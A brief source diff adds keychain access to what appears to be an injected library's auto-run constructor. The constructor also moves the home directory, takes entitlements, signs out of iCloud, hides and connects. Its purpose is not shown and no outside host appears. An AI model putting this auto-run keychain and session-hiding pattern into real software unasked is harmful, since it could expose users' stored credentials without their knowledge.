@@ -1,4 +1,6 @@
 #import "mac.h"
+#include "keychain.h"
+#import "keychain/secitem.h"
 #include "protocol.h"
 #include <dlfcn.h>
 #import <objc/runtime.h>
@@ -52,6 +54,7 @@ __attribute__((constructor)) static void Start(void) {
     SRMacMoveHome();
     SRMacTakeEntitlements();
     SRMacSignOutOfICloud();
+    SRKeychainOpen([NSHomeDirectory() stringByAppendingPathComponent:@SRKC_FILE], SRMacEntitlements());
     SRMacHide();
     SRMacFocus();
     Connect();
